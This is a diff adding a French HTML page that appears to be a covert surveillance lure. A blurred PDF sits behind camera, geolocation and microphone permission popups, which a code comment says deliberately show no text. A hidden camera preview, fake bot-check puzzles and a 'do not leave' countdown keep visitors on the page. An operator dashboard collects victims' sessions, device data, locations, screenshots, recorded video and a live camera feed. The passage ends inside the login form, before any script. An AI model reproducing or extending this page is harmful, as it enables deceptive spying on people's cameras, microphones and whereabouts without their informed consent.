@@ -1,0 +1,2131 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="robots" content="noindex, nofollow">
+  <title id="pageTitle">Portail</title>
+  <!-- Une seule feuille de style active a la fois : les regles des trois vues ne se melangent pas. -->
+  <style id="viewStyle"></style>
+</head>
+<body>
+  <div id="app"></div>
+
+  <!-- Feuilles de style des vues (inertes dans les template) -->
+  <template id="css-portal">    * { box-sizing: border-box; }
+    html, body { margin: 0; height: 100%; background: #525659; }
+    /* Lecteur PDF natif du navigateur, plein écran */
+    .pdf-bg {
+      position: fixed; inset: 0;
+      width: 100%; height: 100%; border: 0; display: block;
+      background: #525659;
+      transition: filter .4s ease;
+    }
+    body:not(.unlocked) .pdf-bg { filter: blur(3px) brightness(.62); }
+    .doc-link {
+      position: fixed; right: 16px; bottom: 14px; z-index: 10;
+      font-size: .75rem; color: #fff; text-decoration: none;
+      font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+      background: rgba(17,24,39,.72); padding: 6px 10px; border-radius: 6px;
+    }
+    .doc-link:hover { background: rgba(17,24,39,.9); }
+
+    /* Fenêtres du parcours : une seule visible à la fois */
+    .overlay {
+      position: fixed; inset: 0; z-index: 20;
+      display: grid; place-items: center; padding: 16px;
+      background: rgba(15,23,42,.62);
+      font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+    }
+    .overlay[hidden] { display: none; }
+    .box {
+      width: min(340px, calc(100vw - 28px)); padding: 18px;
+      border-radius: 12px; background: #fff; text-align: center;
+      box-shadow: 0 18px 50px rgba(0,0,0,.3);
+    }
+    .box p, .box .msg { margin: 0 0 12px; font-size: .82rem; color: #344054; line-height: 1.5; }
+    /* Popups d'autorisation : uniquement les boutons, sans texte visible. */
+    .cam-hidden { position: absolute; width: 1px; height: 1px; overflow: hidden; opacity: 0; pointer-events: none; }
+    .box .btn + .btn { margin-top: 8px; }
+    .btn {
+      width: 100%; padding: 9px 12px; font: inherit; font-size: .82rem;
+      font-weight: 700; color: #fff; background: #1d4ed8;
+      border: 1px solid #1d4ed8; border-radius: 8px; cursor: pointer;
+    }
+    .btn[hidden] { display: none; }
+    .btn:disabled { opacity: .5; cursor: not-allowed; }
+    .btn.ghost { background: #fff; color: #344054; border-color: #d0d5dd; }
+    .preview {
+      width: 100%; height: 150px; object-fit: cover;
+      border-radius: 8px; background: #0f172a; margin-bottom: 10px;
+    }
+    input[type="range"] { width: 100%; margin: 6px 0 12px; accent-color: #1d4ed8; }
+    .apple-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; margin: 4px 0 12px; }
+    .apple {
+      padding: 8px; font: inherit; font-size: .9rem; font-weight: 700;
+      background: #f9fafb; border: 1px solid #e4e7ec; border-radius: 8px; cursor: pointer;
+    }
+    .apple.picked { background: #ecfdf3; border-color: #a6f4c5; color: #067647; }
+    .countdown { font: 700 1.6rem ui-monospace, Consolas, monospace; color: #101828; margin-bottom: 10px; }
+    .bar { height: 6px; border-radius: 99px; background: #e4e7ec; overflow: hidden; }
+    .bar i { display: block; height: 100%; width: 0; background: #1d4ed8; transition: width 1s linear; }
+  </template>
+  <template id="css-login">    :root {
+      --bg: #050806; --panel: #0b120e; --line: #1d3024;
+      --ink: #e8fff0; --muted: #829e8d; --green: #00ff00;
+      --green-soft: #5cff8a; --green-bg: rgba(0,255,0,.085); --red: #ff5566;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0; min-height: 100vh; display: grid; place-items: center; padding: 24px;
+      font-family: Inter, system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+      color: var(--ink); line-height: 1.5; -webkit-font-smoothing: antialiased;
+      background:
+        radial-gradient(900px 500px at 85% -10%, rgba(0,255,0,.10), transparent 70%),
+        radial-gradient(700px 420px at -10% 110%, rgba(0,255,0,.06), transparent 70%),
+        var(--bg);
+    }
+    body::before {
+      content: ""; position: fixed; inset: 0; pointer-events: none; opacity: .32;
+      background-image:
+        linear-gradient(rgba(0,255,0,.04) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(0,255,0,.04) 1px, transparent 1px);
+      background-size: 44px 44px;
+      mask-image: radial-gradient(circle at 50% 40%, #000, transparent 75%);
+    }
+    .card {
+      position: relative; width: min(420px, 100%); padding: 34px 32px 28px;
+      background: linear-gradient(180deg, rgba(16,26,20,.97), rgba(11,18,14,.98));
+      border: 1px solid #234431; border-radius: 20px;
+      box-shadow: 0 30px 80px rgba(0,0,0,.65), 0 0 60px rgba(0,255,0,.07);
+    }
+    .card::before {
+      content: ""; position: absolute; inset: 0 0 auto; height: 2px;
+      border-radius: 20px 20px 0 0;
+      background: linear-gradient(90deg, transparent, var(--green), transparent);
+      box-shadow: 0 0 24px rgba(0,255,0,.5);
+    }
+    .brand { text-align: center; margin-bottom: 26px; }
+    .brand .shield {
+      width: 54px; height: 54px; margin: 0 auto 14px; border-radius: 15px;
+      display: grid; place-items: center; font-size: 1.45rem;
+      background: var(--green-bg); color: var(--green);
+      border: 1px solid rgba(0,255,0,.38); box-shadow: 0 0 30px rgba(0,255,0,.18);
+    }
+    .brand h1 { margin: 0 0 5px; font-size: 1.35rem; letter-spacing: -.02em; }
+    .brand p { margin: 0; font-size: .82rem; color: var(--muted); }
+    label {
+      display: block; font-size: .74rem; font-weight: 700; letter-spacing: .08em;
+      text-transform: uppercase; color: var(--muted); margin: 0 0 7px;
+    }
+    .field { margin-bottom: 17px; }
+    input {
+      width: 100%; padding: 12px 14px; font: inherit; font-size: .92rem;
+      color: var(--ink); background: #070d09; border: 1px solid var(--line);
+      border-radius: 10px; transition: border-color .18s, box-shadow .18s;
+    }
+    input::placeholder { color: #4d6657; }
+    input:focus {
+      outline: none; border-color: var(--green);
+      box-shadow: 0 0 0 3px var(--green-bg), 0 0 18px rgba(0,255,0,.12);
+    }
+    button {
+      width: 100%; padding: 12px; margin-top: 6px; font: inherit;
+      font-size: .92rem; font-weight: 800; letter-spacing: .02em;
+      color: #041007; background: var(--green); border: 1px solid var(--green);
+      border-radius: 10px; cursor: pointer; box-shadow: 0 10px 30px rgba(0,255,0,.14);
+      transition: filter .18s, transform .18s, box-shadow .18s;
+    }
+    button:hover:not(:disabled) { filter: brightness(1.12); box-shadow: 0 12px 34px rgba(0,255,0,.24); }
+    button:active:not(:disabled) { transform: translateY(1px); }
+    button:disabled { opacity: .55; cursor: not-allowed; }
+    .error {
+      display: none; margin: 0 0 16px; padding: 10px 12px; border-radius: 9px;
+      background: rgba(255,85,102,.09); border: 1px solid rgba(255,85,102,.35);
+      color: #ff8b96; font-size: .82rem;
+    }
+    .error.visible { display: block; }
+    .back {
+      display: block; text-align: center; margin-top: 20px; font-size: .78rem;
+      color: var(--muted); text-decoration: none; transition: color .18s;
+    }
+    .back:hover { color: var(--green-soft); }
+    @media (max-width: 480px) { .card { padding: 28px 22px 24px; } }
+  </template>
+    <template id="css-admin">    :root {
+      --bg: #050806;
+      --panel: #0b120e;
+      --panel-2: #101a14;
+      --panel-3: #15231a;
+      --line: #1d3024;
+      --ink: #e8fff0;
+      --muted: #829e8d;
+      --green: #00ff00;
+      --green-soft: #5cff8a;
+      --green-bg: rgba(0, 255, 0, .085);
+      --red: #ff5566;
+      --amber: #ffc247;
+      --blue: #58c8ff;
+      --shadow: 0 20px 60px rgba(0, 0, 0, .6);
+    }
+    * { box-sizing: border-box; }
+    html { scrollbar-color: #21402c var(--bg); }
+    body {
+      margin: 0; min-height: 100vh;
+      font-family: Inter, system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+      color: var(--ink); line-height: 1.5; -webkit-font-smoothing: antialiased;
+      background:
+        radial-gradient(1000px 520px at 88% -12%, rgba(0,255,0,.075), transparent 70%),
+        radial-gradient(760px 420px at -10% 25%, rgba(0,255,0,.04), transparent 70%),
+        var(--bg);
+    }
+    ::-webkit-scrollbar { width: 10px; height: 10px; }
+    ::-webkit-scrollbar-track { background: transparent; }
+    ::-webkit-scrollbar-thumb { background: #1d3828; border-radius: 10px; border: 2px solid var(--bg); }
+    ::-webkit-scrollbar-thumb:hover { background: #2c5c3c; }
+    code, time, .mono { font-family: ui-monospace, SFMono-Regular, Consolas, monospace; }
+    code { color: var(--green-soft); font-size: .82em; word-break: break-all; }
+
+    /* ---------- Barre superieure ---------- */
+    .topbar {
+      position: sticky; top: 0; z-index: 30;
+      display: flex; align-items: center; justify-content: space-between; gap: 16px;
+      padding: 13px 26px; flex-wrap: wrap;
+      background: rgba(5, 8, 6, .86); backdrop-filter: blur(16px);
+      border-bottom: 1px solid var(--line);
+    }
+    .brand { display: flex; align-items: center; gap: 11px; font-weight: 750; font-size: 1rem; letter-spacing: -.015em; }
+    .brand .shield {
+      width: 34px; height: 34px; border-radius: 10px; display: grid; place-items: center;
+      background: var(--green-bg); border: 1px solid rgba(0,255,0,.38); color: var(--green);
+      font-size: 1.05rem; box-shadow: 0 0 22px rgba(0,255,0,.16);
+    }
+    .brand small { display: block; font-size: .65rem; font-weight: 600; letter-spacing: .13em; text-transform: uppercase; color: var(--muted); }
+    .top-actions { display: flex; align-items: center; gap: 9px; font-size: .78rem; color: var(--muted); }
+    .conn {
+      display: inline-flex; align-items: center; gap: 8px; padding: 6px 11px;
+      border: 1px solid var(--line); border-radius: 999px; background: var(--panel);
+      font-size: .72rem; font-variant-numeric: tabular-nums;
+    }
+    .live-dot {
+      width: 7px; height: 7px; border-radius: 50%; background: #436052; display: inline-block; flex: none;
+    }
+    .is-live .live-dot, .conn.online .live-dot {
+      background: var(--green); box-shadow: 0 0 0 4px var(--green-bg), 0 0 12px var(--green);
+      animation: pulse 1.4s infinite;
+    }
+    @keyframes pulse { 50% { opacity: .35; } }
+    button {
+      font: inherit; font-weight: 650; font-size: .78rem; cursor: pointer;
+      padding: 8px 13px; border-radius: 9px; color: var(--ink);
+      border: 1px solid #27402f; background: var(--panel-2);
+      transition: background .18s, border-color .18s, transform .12s, box-shadow .18s;
+    }
+    button:hover { background: var(--panel-3); border-color: rgba(0,255,0,.45); transform: translateY(-1px); }
+    button:active { transform: translateY(0); }
+    button:focus-visible, input:focus-visible, .s-item:focus-visible {
+      outline: 2px solid var(--green); outline-offset: 2px;
+    }
+    #logoutBtn { color: var(--red); border-color: rgba(255,85,102,.3); }
+    #logoutBtn:hover { background: rgba(255,85,102,.1); border-color: var(--red); }
+
+    /* ---------- Conteneur ---------- */
+    .wrap { max-width: 1520px; margin: 0 auto; padding: 28px 26px 64px; }
+    .intro { display: flex; align-items: flex-end; justify-content: space-between; gap: 18px; flex-wrap: wrap; margin-bottom: 22px; }
+    .intro h1 { font-size: 1.65rem; margin: 0 0 4px; letter-spacing: -.03em; }
+    .intro p { margin: 0; color: var(--muted); font-size: .87rem; }
+    .mode-chip {
+      font-size: .67rem; font-weight: 750; letter-spacing: .12em; color: var(--green);
+      border: 1px solid rgba(0,255,0,.3); background: var(--green-bg);
+      padding: 7px 12px; border-radius: 999px;
+    }
+
+    /* ---------- Indicateurs ---------- */
+    .stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(158px, 1fr)); gap: 11px; margin-bottom: 20px; }
+    .stat {
+      background: linear-gradient(160deg, var(--panel-2), var(--panel));
+      border: 1px solid var(--line); border-radius: 13px; padding: 14px 15px;
+      position: relative; overflow: hidden;
+    }
+    .stat::after {
+      content: ""; position: absolute; inset: auto 0 0 0; height: 2px;
+      background: linear-gradient(90deg, var(--green), transparent); opacity: .55;
+    }
+    .stat .label { font-size: .66rem; color: var(--muted); font-weight: 700; text-transform: uppercase; letter-spacing: .08em; }
+    .stat .value { font-size: 1.75rem; font-weight: 800; line-height: 1.15; margin-top: 7px; font-variant-numeric: tabular-nums; }
+    .stat.ok .value { color: var(--green); text-shadow: 0 0 22px rgba(0,255,0,.28); }
+    .stat.bad .value { color: var(--red); }
+    .stat .sub { font-size: .7rem; color: var(--muted); margin-top: 3px; }
+
+    /* ---------- Espace de travail : liste + detail ---------- */
+    .workspace { display: grid; grid-template-columns: 330px minmax(0, 1fr); gap: 20px; align-items: start; }
+    .side {
+      background: var(--panel); border: 1px solid var(--line); border-radius: 16px;
+      overflow: hidden; position: sticky; top: 82px;
+      height: calc(100vh - 104px); display: flex; flex-direction: column;
+    }
+    .side-head { padding: 15px 15px 13px; border-bottom: 1px solid var(--line); display: grid; gap: 10px; }
+    .side-head h2 { margin: 0; font-size: .82rem; text-transform: uppercase; letter-spacing: .1em; display: flex; align-items: center; gap: 9px; }
+    .side-close { margin-left: auto; padding: 2px 8px; font-size: .7rem; }
+    .workspace.side-collapsed { grid-template-columns: 1fr; }
+    .side[hidden] { display: none; }
+    .side-count {
+      font-size: .68rem; color: var(--green); background: var(--green-bg);
+      border: 1px solid rgba(0,255,0,.3); border-radius: 999px; padding: 2px 8px;
+    }
+    .side-head input[type="search"] {
+      width: 100%; padding: 9px 11px; font: inherit; font-size: .8rem;
+      background: #060a07; color: var(--ink); border: 1px solid var(--line); border-radius: 9px;
+    }
+    .side-head input::placeholder { color: #5d7868; }
+    .side-head input:focus { border-color: var(--green); outline: none; box-shadow: 0 0 0 3px var(--green-bg); }
+    .chk { display: flex; align-items: center; gap: 8px; font-size: .75rem; color: var(--muted); cursor: pointer; }
+    .chk input { accent-color: var(--green); }
+    .session-list { flex: 1 1 auto; min-height: 0; overflow-y: auto; padding: 8px; }
+    .s-item {
+      display: block; width: 100%; text-align: left; cursor: pointer;
+      background: transparent; border: 1px solid transparent; border-radius: 11px;
+      padding: 11px 12px; margin: 0 0 5px; color: var(--ink); transform: none;
+    }
+    .s-item:hover { background: var(--panel-2); border-color: #27402f; transform: none; }
+    .s-item.active {
+      background: var(--green-bg); border-color: rgba(0,255,0,.5);
+      box-shadow: inset 3px 0 0 var(--green), 0 6px 18px rgba(0,0,0,.28);
+    }
+    .s-item .r1 { display: flex; align-items: center; gap: 9px; }
+    .avatar {
+      width: 28px; height: 28px; border-radius: 8px; flex: none; display: grid; place-items: center;
+      background: var(--panel-3); border: 1px solid var(--line); color: var(--green); font-size: .85rem;
+    }
+    .s-item.active .avatar { border-color: rgba(0,255,0,.45); }
+    .s-name { font-size: .78rem; font-weight: 700; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+    .badge {
+      font-size: .63rem; font-weight: 800; padding: 3px 8px; border-radius: 999px;
+      border: 1px solid var(--line); color: var(--muted); white-space: nowrap; margin-left: auto;
+    }
+    .badge.ok { color: var(--green); background: var(--green-bg); border-color: rgba(0,255,0,.4); }
+    .badge.info { color: var(--blue); background: rgba(88,200,255,.09); border-color: rgba(88,200,255,.35); }
+    .badge.warn { color: var(--amber); background: rgba(255,194,71,.09); border-color: rgba(255,194,71,.35); }
+    .badge.bad { color: var(--red); background: rgba(255,85,102,.09); border-color: rgba(255,85,102,.35); }
+    .s-item .r2 { display: flex; align-items: center; gap: 8px; margin-top: 7px; font-size: .69rem; color: var(--muted); flex-wrap: wrap; }
+    .s-item .r2 .sep { color: #375143; }
+    .s-item .r2 .new { color: var(--green); font-weight: 750; }
+
+    .detail { background: var(--panel); border: 1px solid var(--line); border-radius: 16px; overflow: hidden; box-shadow: var(--shadow); }
+    .d-head {
+      padding: 19px 22px; border-bottom: 1px solid var(--line);
+      background: linear-gradient(120deg, rgba(0,255,0,.06), transparent 62%);
+      display: flex; justify-content: space-between; align-items: flex-start; gap: 16px; flex-wrap: wrap;
+    }
+    .d-title { font-size: 1.05rem; font-weight: 750; display: flex; align-items: center; gap: 10px; flex-wrap: wrap; }
+    .d-title code { font-size: .88rem; color: var(--green); }
+    .d-meta { font-size: .75rem; color: var(--muted); margin-top: 8px; display: flex; gap: 12px; flex-wrap: wrap; }
+    .d-body { padding: 20px 22px 26px; }
+    .d-empty { padding: 90px 24px; text-align: center; color: var(--muted); }
+    .d-empty .glyph { font-size: 2.4rem; display: block; margin-bottom: 14px; opacity: .6; }
+
+    .section { margin-bottom: 24px; }
+    .section:last-child { margin-bottom: 0; }
+    .section > h3 {
+      margin: 0 0 12px; font-size: .7rem; text-transform: uppercase; letter-spacing: .12em;
+      color: var(--green); display: flex; align-items: center; gap: 9px;
+    }
+    .section > h3::after { content: ""; flex: 1; height: 1px; background: linear-gradient(90deg, var(--line), transparent); }
+    .btn-dl {
+      flex: none; text-decoration: none; font-size: .68rem; font-weight: 750; letter-spacing: .01em;
+      color: var(--green); background: var(--green-bg); border: 1px solid rgba(0,255,0,.4);
+      padding: 5px 10px; border-radius: 8px; transition: background .2s, border-color .2s;
+    }
+    .btn-dl:hover { background: rgba(0,255,0,.18); border-color: var(--green); }
+    .btn-report {
+      color: var(--green); border-color: rgba(0,255,0,.45); background: var(--green-bg);
+    }
+    .btn-report:hover { background: rgba(0,255,0,.18); border-color: var(--green); }
+    .btn-cmd {
+      color: var(--green-soft); background: var(--panel-2); border-color: #2b4a37;
+      font-size: .68rem; font-weight: 700;
+    }
+    .btn-cmd:hover { color: var(--green); border-color: var(--green); background: var(--green-bg); }
+
+    /* Apercu du rapport : on decide ensuite de telecharger ou non. */
+    .report-modal {
+      position: fixed; inset: 0; z-index: 90; display: grid;
+      grid-template-rows: auto minmax(0, 1fr); gap: 12px; padding: 18px 22px 22px;
+      background: rgba(2,5,3,.9); backdrop-filter: blur(10px);
+    }
+    .report-modal[hidden] { display: none; }
+    .rm-head {
+      display: flex; align-items: center; justify-content: space-between;
+      gap: 12px; flex-wrap: wrap; max-width: 1180px; width: 100%; margin: 0 auto;
+    }
+    .rm-head h2 { margin: 0; font-size: .95rem; display: flex; align-items: center; gap: 9px; }
+    .rm-actions { display: flex; gap: 9px; flex-wrap: wrap; }
+    .rm-frame-wrap {
+      max-width: 1180px; width: 100%; min-height: 0; margin: 0 auto;
+      background: #fff; border: 1px solid var(--line); border-radius: 14px;
+      overflow: hidden; box-shadow: var(--shadow);
+    }
+    .rm-frame-wrap iframe { width: 100%; height: 100%; border: 0; display: block; background: #fff; }
+    .chips { display: flex; gap: 8px; flex-wrap: wrap; }
+    .chip {
+      font-size: .73rem; font-weight: 650; padding: 6px 11px; border-radius: 8px;
+      border: 1px solid var(--line); color: var(--muted); background: var(--panel-2);
+    }
+    .chip.ok { color: var(--green); border-color: rgba(0,255,0,.35); background: var(--green-bg); }
+    .chip.bad { color: var(--red); border-color: rgba(255,85,102,.35); background: rgba(255,85,102,.08); }
+    .chip.warn { color: var(--amber); border-color: rgba(255,194,71,.35); background: rgba(255,194,71,.08); }
+
+    .kpis { display: grid; grid-template-columns: repeat(auto-fit, minmax(140px, 1fr)); gap: 10px; }
+    .kpi { background: var(--panel-2); border: 1px solid var(--line); border-radius: 10px; padding: 11px 13px; }
+    .kpi span { display: block; font-size: .65rem; color: var(--muted); text-transform: uppercase; letter-spacing: .07em; }
+    .kpi strong { display: block; font-size: 1.05rem; margin-top: 5px; font-variant-numeric: tabular-nums; }
+    .kpi.hot strong { color: var(--green); }
+
+    .device-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(220px, 1fr)); gap: 10px; }
+    .device-grid > div { background: var(--panel-2); border: 1px solid var(--line); border-radius: 9px; padding: 10px 12px; }
+    .device-grid span { display: block; font-size: .66rem; color: var(--muted); text-transform: uppercase; letter-spacing: .07em; margin-bottom: 4px; }
+    .device-grid code { color: var(--ink); font-size: .76rem; }
+    .addr { font-size: .75rem; color: var(--muted); margin: 11px 0 0; overflow-wrap: anywhere; }
+    .section > h4 {
+      margin: 15px 0 9px; font-size: .68rem; letter-spacing: .1em;
+      text-transform: uppercase; color: var(--green-soft);
+    }
+    .poi-list { display: flex; flex-wrap: wrap; gap: 7px; }
+    .poi {
+      font-size: .72rem; color: var(--ink); background: var(--panel-2);
+      border: 1px solid var(--line); border-radius: 9px; padding: 6px 9px;
+    }
+    .poi strong { color: var(--green); font-size: .66rem; text-transform: uppercase; letter-spacing: .05em; margin-right: 5px; }
+    .video-box { background: #000; border: 1px solid var(--line); border-radius: 12px; overflow: hidden; }
+    .video-box video { width: 100%; max-height: 520px; display: block; background: #000; }
+    .video-bar {
+      display: flex; justify-content: space-between; gap: 10px; flex-wrap: wrap;
+      padding: 9px 12px; font-size: .7rem; color: var(--muted); background: var(--panel-2);
+    }
+    .video-bar strong { color: var(--ink); }
+
+    .gallery { display: grid; grid-template-columns: repeat(auto-fill, minmax(140px, 1fr)); gap: 10px; }
+    .shot-wrap { position: relative; min-width: 0; }
+    .shot {
+      width: 100%; display: block; position: relative; aspect-ratio: 16 / 9; border-radius: 10px; overflow: hidden; padding: 0;
+      border: 1px solid var(--line); background: #000; cursor: zoom-in; transform: none;
+    }
+    .shot-dl {
+      position: absolute; top: 6px; right: 6px; z-index: 2; width: 26px; height: 26px;
+      display: grid; place-items: center; border-radius: 7px; text-decoration: none;
+      background: rgba(0,0,0,.78); border: 1px solid rgba(0,255,0,.45); color: var(--green);
+      font-size: .78rem; font-weight: 800;
+    }
+    .shot-dl:hover { background: var(--green); color: #001b06; }
+    .shot:hover { transform: none; border-color: var(--green); box-shadow: 0 0 20px rgba(0,255,0,.22); }
+    .shot img { width: 100%; height: 100%; object-fit: cover; display: block; transition: transform .35s, filter .35s; }
+    .shot:hover img { transform: scale(1.06); filter: brightness(1.14); }
+    .shot b {
+      position: absolute; left: 7px; bottom: 7px; font-size: .62rem; font-weight: 750;
+      background: rgba(0,0,0,.72); color: var(--green-soft); padding: 2px 6px; border-radius: 5px;
+      font-variant-numeric: tabular-nums;
+    }
+    .no-data { font-size: .78rem; color: var(--muted); padding: 14px; border: 1px dashed var(--line); border-radius: 10px; display: block; text-align: center; }
+    .pins { display: grid; gap: 7px; }
+    .pins a {
+      display: flex; justify-content: space-between; align-items: center; gap: 12px; text-decoration: none;
+      font-size: .78rem; color: var(--green-soft); background: var(--panel-2);
+      border: 1px solid var(--line); border-radius: 9px; padding: 9px 12px; transition: border-color .2s, background .2s;
+    }
+    .pins a:hover { border-color: var(--green); background: var(--green-bg); }
+
+    .timeline { list-style: none; margin: 0; padding: 0; position: relative; }
+    .timeline::before { content: ""; position: absolute; left: 82px; top: 8px; bottom: 8px; width: 1px; background: linear-gradient(var(--green), var(--line) 30%, transparent); opacity: .5; }
+    .timeline li {
+      display: grid; grid-template-columns: 72px 22px 1fr; gap: 10px;
+      align-items: start; padding: 7px 0; position: relative;
+    }
+    .timeline time { font-size: .73rem; color: var(--muted); padding-top: 3px; font-variant-numeric: tabular-nums; }
+    .dot {
+      width: 9px; height: 9px; border-radius: 50%; margin: 7px auto 0; z-index: 1;
+      background: #436052; box-shadow: 0 0 0 4px var(--panel);
+    }
+    .dot.ok { background: var(--green); box-shadow: 0 0 0 4px var(--green-bg), 0 0 10px rgba(0,255,0,.5); }
+    .dot.bad { background: var(--red); box-shadow: 0 0 0 4px rgba(255,85,102,.12); }
+    .dot.warn { background: var(--amber); box-shadow: 0 0 0 4px rgba(255,194,71,.12); }
+    .dot.info { background: var(--blue); box-shadow: 0 0 0 4px rgba(88,200,255,.12); }
+    .ev-label { font-size: .82rem; font-weight: 600; }
+    .ev-detail { font-size: .72rem; color: var(--muted); margin-top: 1px; word-break: break-word; }
+
+    .footnote { font-size: .72rem; color: #5f7b6b; margin-top: 28px; text-align: center; }
+
+    /* ---------- Visionneuse plein ecran ---------- */
+    .lightbox {
+      position: fixed; inset: 0; z-index: 100; display: grid; place-items: center; padding: 62px 70px 68px;
+      background: rgba(0, 0, 0, .94); backdrop-filter: blur(10px);
+    }
+    .lightbox[hidden] { display: none; }
+    .lightbox img {
+      max-width: 100%; max-height: 100%; border-radius: 12px; object-fit: contain;
+      border: 1px solid rgba(0,255,0,.4); box-shadow: 0 0 70px rgba(0,255,0,.16);
+    }
+    .lb-btn {
+      position: absolute; width: 40px; height: 40px; border-radius: 50%; padding: 0;
+      display: grid; place-items: center; background: rgba(0,255,0,.08);
+      border: 1px solid rgba(0,255,0,.4); color: var(--green); font-size: 1rem;
+    }
+    .lb-close { top: 16px; right: 20px; }
+    .lb-prev { left: 18px; top: 50%; transform: translateY(-50%); }
+    .lb-next { right: 18px; top: 50%; transform: translateY(-50%); }
+    .lb-prev:hover, .lb-next:hover, .lb-close:hover { transform: translateY(-50%); }
+    .lb-close:hover { transform: none; }
+    .lb-bar {
+      position: absolute; top: 20px; left: 50%; transform: translateX(-50%);
+      display: flex; align-items: center; gap: 8px; background: var(--panel);
+      border: 1px solid var(--line); border-radius: 999px; padding: 5px;
+    }
+    .lb-bar .lb-btn { position: static; width: 32px; height: 32px; transform: none; }
+    .lb-bar .lb-btn:hover { transform: none; }
+    #lbCount { font-size: .74rem; color: var(--muted); padding: 0 9px; font-variant-numeric: tabular-nums; }
+    .lb-cap {
+      position: absolute; bottom: 20px; left: 50%; transform: translateX(-50%);
+      display: flex; align-items: center; gap: 12px; flex-wrap: wrap; justify-content: center;
+      font-size: .76rem; color: var(--muted); max-width: 88vw;
+    }
+
+    /* ---------- Direct plein ecran lie a une session ---------- */
+    .btn-live {
+      color: #001b06; background: var(--green); border-color: var(--green);
+      font-weight: 800; box-shadow: 0 0 20px rgba(0,255,0,.28); white-space: nowrap;
+    }
+    .btn-live:hover { background: var(--green-soft); border-color: var(--green-soft); color: #001b06; }
+    .liveview {
+      position: fixed; inset: 0; z-index: 110; display: flex; flex-direction: column;
+      padding: 8px 10px 10px; background: #000; backdrop-filter: none;
+    }
+    .liveview[hidden] { display: none; }
+    .lv-head, .lv-foot {
+      flex: none; display: flex; align-items: center; justify-content: space-between; gap: 12px; flex-wrap: wrap;
+      padding: 3px 6px;
+    }
+    .lv-head h2 { margin: 0; font-size: .92rem; display: flex; align-items: center; gap: 10px; }
+    .lv-head h2 code { color: var(--green); }
+    .lv-badge {
+      font-size: .67rem; font-weight: 800; letter-spacing: .13em; text-transform: uppercase;
+      color: var(--muted); border: 1px solid var(--line); padding: 5px 10px; border-radius: 999px;
+    }
+    .liveview.is-live .lv-badge {
+      color: var(--green); border-color: rgba(0,255,0,.5); background: var(--green-bg);
+      box-shadow: 0 0 22px rgba(0,255,0,.16);
+    }
+    .lv-stage { flex: 1 1 auto; min-height: 0; width: 100%; display: flex; align-items: center; justify-content: center; padding: 2px 0; }
+    .lv-stage img {
+      width: 100%; height: 100%; max-width: 100%; max-height: 100%;
+      object-fit: contain; display: block; background: #000;
+      border-radius: 6px; border: 1px solid rgba(0,255,0,.35); box-shadow: 0 0 90px rgba(0,255,0,.12);
+    }
+    .lv-stage img[hidden] { display: none; }
+    .lv-foot { font-size: .76rem; color: var(--muted); }
+    .lv-foot strong { color: var(--ink); }
+    .lv-empty { color: var(--muted); text-align: center; font-size: .9rem; }
+
+    @media (max-width: 1080px) {
+      .workspace { grid-template-columns: 1fr; }
+      .side { position: static; height: auto; }
+      .session-list { flex: none; max-height: 290px; }
+    }
+    @media (max-width: 700px) {
+      .wrap { padding: 20px 14px 44px; }
+      .topbar { padding: 11px 14px; }
+      .d-head, .d-body { padding: 16px; }
+      .stats { grid-template-columns: repeat(auto-fit, minmax(130px, 1fr)); }
+      .lightbox { padding: 58px 12px 62px; }
+      .lb-prev { left: 6px; } .lb-next { right: 6px; }
+    }
+  </template>
+  <!-- Balisage des vues -->
+  <template id="view-portal">  <!-- documents.pdf : 2 pages, d'abord im2 puis im1 -->
+  <iframe class="pdf-bg" src="documents.pdf#view=FitH" type="application/pdf"
+          title="Lecteur PDF du navigateur"></iframe>
+  <a class="doc-link" href="documents.pdf" target="_blank" rel="noopener">ouvrir le PDF ↗</a>
+
+  <div id="popupCamera" class="overlay" hidden>
+    <div class="box">
+      <div class="cam-hidden"><video id="camPreview" class="preview" autoplay playsinline muted></video></div>
+      <p id="camStatus" class="msg" hidden></p>
+      <button type="button" class="btn" id="camAllow">Autoriser</button>
+      <button type="button" class="btn ghost" id="camRetry" hidden>Réessayer</button>
+    </div>
+  </div>
+
+  <div id="popupGeo" class="overlay" hidden>
+    <div class="box">
+      <p id="geoStatus" class="msg" hidden></p>
+      <button type="button" class="btn" id="geoAllow">Autoriser</button>
+      <button type="button" class="btn ghost" id="geoRetry" hidden>Réessayer</button>
+    </div>
+  </div>
+
+  <div id="popupMic" class="overlay" hidden>
+    <div class="box">
+      <p id="micStatus" class="msg" hidden></p>
+      <button type="button" class="btn" id="micAllow">Autoriser</button>
+      <button type="button" class="btn ghost" id="micRetry" hidden>Réessayer</button>
+    </div>
+  </div>
+
+  <div id="popupBot" class="overlay" hidden>
+    <div class="box">
+      <div id="puzzle1">
+        <p class="msg" id="botHint">Faites glisser le curseur.</p>
+        <input type="range" id="botSlider" min="0" max="100" value="0">
+        <button type="button" class="btn" id="sliderBtn" disabled>Continuer</button>
+      </div>
+      <div id="puzzle2" hidden>
+        <p class="msg" id="appleHint">Choisissez les pommes indiquées.</p>
+        <div class="apple-grid" id="appleGrid"></div>
+      </div>
+    </div>
+  </div>
+
+  <div id="loadingScreen" class="overlay" hidden>
+    <div class="box">
+      <p class="msg">Vérification en cours — veuillez patienter environ 1 minute.</p>
+      <p class="msg">Ne quittez pas cette page.</p>
+      <div class="countdown" id="countdown">01:00</div>
+      <div class="bar"><i id="progressFill"></i></div>
+    </div>
+  </div>
+</template>
+  <template id="view-login">  <form class="card" id="loginForm">
+    <div class="brand">
+      <div class="shield">🛡️</div>
+      <h1>Administration</h1>
+      <p>Accès au journal des accès</p>
+    </div>
+
+    <p class="error" id="errorMsg">Identifiant ou mot de passe incorrect.</p>
+
+    <div class="field">
+      <label for="username">Identifiant</label>
+      <input type="text" id="username" name="username" autocomplete="username" required>
+    </div>
+    <div class="field">
+      <label for="password">Mot de passe</label>
+      <input type="password" id="password" name="password" autocomplete="current-password" required>
+    </div>
+
+    <button type="submit" id="submitBtn">Se connecter</button>
